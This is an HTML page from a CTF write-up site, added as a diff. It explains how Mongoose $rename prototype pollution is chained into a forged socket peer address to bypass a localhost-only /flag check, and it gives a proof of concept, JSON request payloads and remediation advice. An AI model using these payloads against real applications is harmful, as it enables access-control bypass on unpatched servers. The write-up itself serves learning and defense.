@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Secure Note</title>
+<link rel="stylesheet" href="../assets/style.css">
+<link rel="stylesheet" href="../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2><a href="../ctfs/index.html">CTFS</a></h2>
+    <a class="nav-item" href="../index.html">Home</a>
+    <details class="nav-folder"><summary><span class="folder"></span>CTFS</summary><div class="nav-children"><details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../ctfs/nitectf/index.html">niteCTF</a></summary><div class="nav-children"><a class="nav-item" href="../ctfs/nitectf/curator-bot.html">Curator Bot</a></div></details><details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../ctfs/bsidectf/index.html">BsideCtf</a></summary><div class="nav-children"><a class="nav-item" href="../ctfs/bsidectf/lfi-idor.html">LFI to IDOR</a><a class="nav-item" href="../ctfs/bsidectf/ssti-query-params.html">SSTI filter bypass</a><a class="nav-item" href="../ctfs/bsidectf/orderby-oracle.html">ORDER BY oracle</a><a class="nav-item" href="../ctfs/bsidectf/prisma-oracle.html">Prisma filter oracle</a></div></details></div></details>
+    <details class="nav-folder" open><summary><span class="folder"></span><a class="folder-link" href="../htb/index.html">HTB</a></summary><div class="nav-children"><a class="nav-item active" href="../htb/trea-portal.html">Trea Portal</a><a class="nav-item active" href="../htb/secure-note.html">Secure Note</a></div></details>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.add('menu-open')" aria-label="Open menu">Menu</button>
+      <span class="tb-title">Secure Note</span>
+    </div>
+    <div class="content">
+<p class="crumbs"><a href="index.html">HTB</a><span>/</span>Secure Note</p>
+<h1 class="small">Secure Note</h1>
+<p class="challenge">A prototype pollution bug in a note update route lets you forge a fake peer connection and slip past a localhost-only /flag check.</p>
+<div class="part" style="border-left-color:#fcd34d">
+<h2>Summary</h2>
+<p>This app is a simple note-taking tool. It has a <code>/flag</code> page that only works if you’re connecting from localhost (your own computer, address <code>127.0.0.1</code>). The idea is: only someone already inside the server can get the flag.</p>
+<p>The problem is a bug called prototype pollution. In JavaScript, every object quietly borrows properties from a shared “template” object called <code>Object.prototype</code>. If you can add a property to the prototype, every object in the whole app can suddenly see that property too, even if nobody put it there directly.</p>
+<p>The app has an update feature for notes that doesn’t deal with user input properly. This lets an attacker sneak in a special MongoDB operator, <code>$rename</code>, and use it to write data onto that prototype instead of onto a normal note. Once that’s done, the attacker can make the server itself believe it’s talking to a local connection, even though the real request came from somewhere else. This bypasses the /flag page’s security check and leaks the flag.</p>
+</div>
+<div class="part" style="border-left-color:#9333ea">
+<h2>Code Analysis</h2>
+<p>Starting with the flag route: we can reach it at <code>/flag</code>, but there’s a condition. The handler checks the real network connection, and only allows localhost addresses through:</p>
+<pre class="code">app.<span class="tok-f">get</span>(<span class="tok-s">'/flag'</span>, (req, res) =&gt; {
+    <span class="tok-k">const</span> remoteAddress = req.connection.remoteAddress;
+    <span class="tok-k">if</span> (remoteAddress === <span class="tok-s">'127.0.0.1'</span> || remoteAddress === <span class="tok-s">'::1'</span> || remoteAddress === <span class="tok-s">'::ffff:127.0.0.1'</span>) {
+        res.<span class="tok-f">send</span>(<span class="tok-k">process</span>.env.FLAG ?? <span class="tok-s">'HTB{f4k3_fl4g_f0r_t3st1ng}'</span>);
+    } <span class="tok-k">else</span> {
+        res.<span class="tok-f">status</span>(<span class="tok-n">403</span>).<span class="tok-f">json</span>({ Message: <span class="tok-s">'Access denied'</span> });
+    }
+});</pre>
+<p>Looking at the MongoDB model, the note schema only allows two fields, both strings:</p>
+<pre class="code"><span class="tok-k">const</span> Note = mongoose.<span class="tok-f">model</span>(<span class="tok-s">'Note'</span>, <span class="tok-k">new</span> mongoose.<span class="tok-f">Schema</span>({
+    title: String,
+    content: String,
+}));</pre>
+<p>The update route is the actual hole. It takes whatever JSON the user sends and hands it straight to MongoDB, with no cleanup:</p>
+<pre class="code">app.<span class="tok-f">post</span>(<span class="tok-s">'/update'</span>, <span class="tok-k">async</span> (req, res) =&gt; {
+    <span class="tok-k">try</span> {
+        <span class="tok-k">const</span> { noteId } = req.body;
+        <span class="tok-k">await</span> Note.<span class="tok-f">findByIdAndUpdate</span>(noteId, req.body);
+        <span class="tok-k">let</span> result = <span class="tok-k">await</span> Note.<span class="tok-f">find</span>({ _id: noteId });
+        res.<span class="tok-f">json</span>(result);
+    } <span class="tok-k">catch</span> (error) {
+        console.<span class="tok-f">error</span>(error);
+        res.<span class="tok-f">status</span>(<span class="tok-n">500</span>).<span class="tok-f">json</span>({ Message: <span class="tok-s">"An error occurred"</span> });
+    }
+});</pre>
+<p>Checking the packages, this app uses Mongoose 7.2.4, which has a known bug: a prototype pollution issue in <code>document.js</code>, reachable through update calls such as <code>findByIdAndUpdate()</code>, that can lead to remote code execution.</p>
+<p class="label">Proof of concept for the Mongoose bug:</p>
+<pre class="code"><span class="tok-k">import</span> { connect, model, Schema } <span class="tok-k">from</span> <span class="tok-s">'mongoose'</span>;
+
+<span class="tok-k">await</span> <span class="tok-f">connect</span>(<span class="tok-s">'mongodb://127.0.0.1:27017/exploit'</span>);
+
+<span class="tok-k">const</span> Example = <span class="tok-f">model</span>(<span class="tok-s">'Example'</span>, <span class="tok-k">new</span> <span class="tok-f">Schema</span>({ hello: String }));
+
+<span class="tok-k">const</span> example = <span class="tok-k">await</span> <span class="tok-k">new</span> <span class="tok-f">Example</span>({ hello: <span class="tok-s">'world!'</span> }).<span class="tok-f">save</span>();
+<span class="tok-k">await</span> Example.<span class="tok-f">findByIdAndUpdate</span>(example._id, {
+    $rename: {
+        hello: <span class="tok-s">'__proto__.polluted'</span>
+    }
+});
+
+<span class="tok-c">// this is what causes the pollution</span>
+<span class="tok-k">await</span> Example.<span class="tok-f">find</span>();
+
+<span class="tok-k">const</span> test = {};
+console.<span class="tok-f">log</span>(test.polluted); <span class="tok-c">// world!</span>
+console.<span class="tok-f">log</span>(Object.prototype); <span class="tok-c">// [Object: null prototype] { polluted: 'world!' }</span>
+
+<span class="tok-k">process</span>.<span class="tok-f">exit</span>();</pre>
+<p>So simply: if you send a <code>$rename</code> operator and point it at <code>__proto__</code>, Mongoose will actually write onto <code>Object.prototype</code> instead of onto the note.</p>
+<p>At first I thought the route would be easy: just pollute <code>__proto__.remoteAddress</code>, which would affect <code>req.connection.remoteAddress</code> and give it the localhost value. After a while I understood that this isn’t possible, even though the pollution idea itself was valid.</p>
+<p class="label">Why it doesn’t work</p>
+<p><code>req.connection</code> (<code>req.socket</code>) is a real <code>net.Socket</code> instance. In Node.js, <code>remoteAddress</code> isn’t a plain data property we can directly pollute — it’s defined as a getter on <code>Socket.prototype</code>.</p>
+<div class="note">A getter is not a normal stored value. It’s a property that runs a function every time you read it.</div>
+<p>Property lookup for remoteAddress starts on the socket’s own properties, then walks up the chain to Socket.prototype, and keeps going until it would reach Object.prototype. But the walk stops at the first match, so once it finds the getter on Socket.prototype, it never gets any further:</p>
+<pre class="code">lookup for <span class="tok-s">"remoteAddress"</span>:
+→ own property of the socket instance?               no
+→ Socket.prototype.remoteAddress                      getter found HERE, lookup stops
+→ Object.prototype.remoteAddress (what we polluted)   never reached</pre>
+<p>This looked safe at first, since remoteAddress comes from a real network socket, not from anything the user controls directly. But digging deeper into Node’s own net.js shows how it’s actually built:</p>
+<pre class="code"><span class="tok-f">protoGetter</span>(<span class="tok-s">'remoteAddress'</span>, <span class="tok-k">function</span> <span class="tok-f">remoteAddress</span>() {
+    <span class="tok-k">return</span> this.<span class="tok-f">_getpeername</span>().address;
+});</pre>
+<p>And <code>_getpeername()</code> looks like this:</p>
+<pre class="code">Socket.prototype._getpeername = <span class="tok-k">function</span>() {
+    <span class="tok-k">if</span> (!this._handle || !this._handle.getpeername) {
+        <span class="tok-k">return</span> this._peername || {};
+    } <span class="tok-k">else</span> <span class="tok-k">if</span> (!this._peername) {
+        this._peername = {};
+        this._handle.<span class="tok-f">getpeername</span>(this._peername);
+    }
+    <span class="tok-k">return</span> this._peername;
+};</pre>
+<p>This function returns <code>_peername</code>, which holds the TCP peer info for the real connection: its address, family and port, defined elsewhere in Node’s net.js:</p>
+<pre class="code"><span class="tok-f">protoGetter</span>(<span class="tok-s">'remoteAddress'</span>, <span class="tok-k">function</span> <span class="tok-f">remoteAddress</span>() {
+    <span class="tok-k">return</span> this.<span class="tok-f">_getpeername</span>().address;   <span class="tok-c">// asks for the whole thing, takes .address</span>
+});
+
+<span class="tok-f">protoGetter</span>(<span class="tok-s">'remoteFamily'</span>, <span class="tok-k">function</span> <span class="tok-f">remoteFamily</span>() {
+    <span class="tok-k">return</span> this.<span class="tok-f">_getpeername</span>().family;    <span class="tok-c">// asks for the whole thing, takes .family</span>
+});
+
+<span class="tok-f">protoGetter</span>(<span class="tok-s">'remotePort'</span>, <span class="tok-k">function</span> <span class="tok-f">remotePort</span>() {
+    <span class="tok-k">return</span> this.<span class="tok-f">_getpeername</span>().port;      <span class="tok-c">// asks for the whole thing, takes .port</span>
+});</pre>
+<p><code>_getpeername()</code> first checks whether <code>_peername</code> already exists. If it does, it’s used as-is. If it doesn’t, these lines run instead, asking the OS directly:</p>
+<pre class="code">this._peername = {};                       <span class="tok-c">// sets an OWN property on this socket</span>
+this._handle.<span class="tok-f">getpeername</span>(this._peername);  <span class="tok-c">// fills it with the real OS-level peer info</span></pre>
+<p>The check <code>if (!this._peername)</code> is a plain truthiness check, not protected in any special way. If <code>_peername</code> doesn’t already exist on this one connection, JavaScript looks for it elsewhere, including on <code>Object.prototype</code>. If we put a fake <code>_peername</code> there, the function skips asking the OS entirely and just hands back our fake data.</p>
+<p>The real OS response looks like this:</p>
+<pre class="code">{<span class="tok-s">"address"</span>: <span class="tok-s">"127.0.0.1"</span>, <span class="tok-s">"family"</span>: <span class="tok-s">"IPv4"</span>, <span class="tok-s">"port"</span>: <span class="tok-n">1234</span>}</pre>
+<p>My first attempt put that value in a note’s content, then renamed it onto <code>__proto__._peername</code>:</p>
+<pre class="code">POST /create
+{<span class="tok-s">"title"</span>: <span class="tok-s">"x"</span>, <span class="tok-s">"content"</span>: <span class="tok-s">"{\"address\": \"127.0.0.1\", \"family\":\"IPv4\", \"port\": 1234}"</span>}</pre>
+<pre class="code">POST /update
+{<span class="tok-s">"noteId"</span>: <span class="tok-s">"&lt;id&gt;"</span>, <span class="tok-s">"$rename"</span>: {<span class="tok-s">"content"</span>: <span class="tok-s">"__proto__._peername"</span>}}</pre>
+<p>This should pollute <code>_peername</code>, so that the next request to /flag reads the localhost address. It didn’t work.</p>
+<p>The OS normally returns <code>_peername</code> as an object, and <code>remoteAddress</code> only reads <code>_peername.address</code> off it. The fake value I submitted is a string, not an object, because the app only accepts strings for content:</p>
+<pre class="code">app.<span class="tok-f">post</span>(<span class="tok-s">'/create'</span>, <span class="tok-k">async</span> (req, res) =&gt; {
+    <span class="tok-k">try</span> {
+        <span class="tok-k">const</span> { title, content } = req.body;
+        <span class="tok-k">if</span> (<span class="tok-k">typeof</span> title !== <span class="tok-s">'string'</span> || <span class="tok-k">typeof</span> content !== <span class="tok-s">'string'</span>) {
+            res.<span class="tok-f">status</span>(<span class="tok-n">400</span>).<span class="tok-f">json</span>({ Message: <span class="tok-s">'Invalid title or content'</span> });
+            <span class="tok-k">return</span>;
+        }</pre>
+<p>And even changing the data later through /update doesn’t help, since the field is still defined as a string on the schema.</p>
+<p>The real bypass is to pollute <code>_peername.address</code> directly instead. We pollute <code>_peername</code> so it takes our (string) value, but when the app looks for <code>_peername.address</code>, it isn’t on that string, so the lookup keeps walking the prototype chain. If we also pollute <code>Object.prototype.address</code>, that walk picks it up there, letting us skip the /create type restriction entirely:</p>
+<pre class="code">_peername.address              → undefined
+    → String.prototype           → undefined
+        → Object.prototype       → we pollute Object.prototype.address here
+            → null</pre>
+</div>
+<div class="part" style="border-left-color:#7e22ce">
+<h2>Exploitation Steps</h2>
+<p><b>1.</b> Create or find a note with a real ID, since <code>$rename</code> only works on fields that already exist on a real document.</p>
+<pre class="code">{<span class="tok-s">"title"</span>: <span class="tok-s">"x"</span>, <span class="tok-s">"content"</span>: <span class="tok-s">"placeholder"</span>}</pre>
+<p><b>2.</b> Set that note's content field to a normal string. The exact text doesn't matter, it just needs to not be empty.</p>
+<pre class="code">{<span class="tok-s">"noteId"</span>: <span class="tok-s">"&lt;id&gt;"</span>, <span class="tok-s">"content"</span>: <span class="tok-s">"anything"</span>}</pre>
+<p><b>3.</b> Send the <code>$rename</code> payload to move that field onto <code>Object.prototype</code>, under the name <code>_peername</code>.</p>
+<pre class="code">{<span class="tok-s">"noteId"</span>: <span class="tok-s">"&lt;id&gt;"</span>, <span class="tok-s">"$rename"</span>: {<span class="tok-s">"content"</span>: <span class="tok-s">"__proto__._peername"</span>}}</pre>
+<p>This tricks <code>_getpeername()</code> into thinking a peer name was already saved, because <code>if (!this._peername)</code> now sees a truthy value, even though nothing real was ever computed.</p>
+<p><b>4.</b> Also pollute <code>Object.prototype.address</code> the same way, with the string of the localhost address.</p>
+<pre class="code">{<span class="tok-s">"noteId"</span>: <span class="tok-s">"&lt;id2&gt;"</span>, <span class="tok-s">"content"</span>: <span class="tok-s">"127.0.0.1"</span>}</pre>
+<p>then</p>
+<pre class="code">{<span class="tok-s">"noteId"</span>: <span class="tok-s">"&lt;id2&gt;"</span>, <span class="tok-s">"$rename"</span>: {<span class="tok-s">"content"</span>: <span class="tok-s">"__proto__.address"</span>}}</pre>
+<p>When <code>remoteAddress</code> later reads <code>.address</code> off the fake, truthy, boxed string value, it falls through to this polluted property and returns <code>127.0.0.1</code>.</p>
+<p><b>5.</b> Open a brand new connection to /flag, and check the response.</p>
+<pre class="code">GET /flag HTTP/<span class="tok-n">1.1</span>
+Host: &lt;target&gt;</pre>
+<p>If everything landed correctly, this returns the flag instead of a 403, because the server now believes the request came from <code>127.0.0.1</code>.</p>
+</div>
+<div class="part" style="border-left-color:#fcd34d">
+<h2>Remediation</h2>
+<div class="card-grid" style="grid-template-columns:1fr">
+<div class="lesson"><span class="tag">Fix 1</span><p><b>Upgrade Mongoose past 7.3.4.</b> This specific prototype pollution bug (through $rename in update calls) was patched there. This fixes the root cause and closes every gadget that depends on it, not just this one.</p></div>
+<div class="lesson"><span class="tag">Fix 2</span><p><b>Never pass raw, unfiltered req.body straight into a MongoDB update call.</b> Build an explicit object with only the fields you expect (title, content), and ignore everything else the user sent, including any $-prefixed operators.</p></div>
+<div class="lesson"><span class="tag">Fix 3</span><p><b>Strip dangerous keys before using any user input as an object.</b> Reject or delete any key named __proto__, constructor, or prototype before it ever reaches a database call or a plain-object merge.</p></div>
+<div class="lesson"><span class="tag">Fix 4</span><p><b>Don't trust local-only IP checks as your only defense for something sensitive.</b> Pair it with something else, like a secret token, or run the check behind infrastructure the app itself can't influence.</p></div>
+<div class="lesson"><span class="tag">Fix 5</span><p><b>Keep dependencies patched generally, not just Mongoose.</b> Prototype pollution bugs show up across many popular libraries, and the impact often reaches far outside the library itself, including into Node's own built-in code, as shown here.</p></div>
+</div>
+</div>
+
+    </div>
+  </div>
+</div>
+<script src="../assets/lights.js"></script>
+</body>
+</html>
